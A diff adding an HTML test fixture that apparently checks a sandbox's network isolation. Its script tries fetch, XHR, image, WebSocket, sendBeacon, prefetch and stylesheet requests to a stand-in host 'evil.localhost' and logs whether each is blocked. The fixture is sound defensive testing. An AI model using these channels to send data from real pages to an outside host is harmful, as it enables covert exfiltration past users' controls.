@@ -1,0 +1,13 @@
+<!DOCTYPE html><title>network</title><script>
+const report = (name, blocked, detail) => console.error("ATTACK " + JSON.stringify({ name, blocked, detail: String(detail ?? "") }));
+const evil = "http://evil.localhost:__EVIL__";
+fetch(evil + "/fetch").then(() => report("fetch", false, "resolved"), (error) => report("fetch", true, error.name));
+fetch("https://example.com/").then(() => report("fetch.https", false, "resolved"), (error) => report("fetch.https", true, error.name));
+const xhr = new XMLHttpRequest(); xhr.onerror = () => report("xhr", true, "error"); xhr.onload = () => report("xhr", false, "loaded");
+try { xhr.open("GET", evil + "/xhr"); xhr.send(); } catch (error) { report("xhr", true, error.name); }
+const img = new Image(); img.onerror = () => report("img", true, "error"); img.onload = () => report("img", false, "loaded"); img.src = evil + "/img.png";
+try { const socket = new WebSocket("ws://evil.localhost:__EVIL__/ws"); socket.onerror = () => report("websocket", true, "error"); socket.onopen = () => report("websocket", false, "open"); } catch (error) { report("websocket", true, error.name); }
+try { report("beacon", navigator.sendBeacon(evil + "/beacon", "x") ? "check" : true, "the harness checks the evil host"); } catch (error) { report("beacon", true, error.name); }
+const prefetch = document.createElement("link"); prefetch.rel = "prefetch"; prefetch.href = evil + "/prefetch"; document.head.append(prefetch);
+const css = document.createElement("link"); css.rel = "stylesheet"; css.href = evil + "/style.css"; css.onerror = () => report("stylesheet", true, "error"); css.onload = () => report("stylesheet", false, "loaded"); document.head.append(css);
+</script>
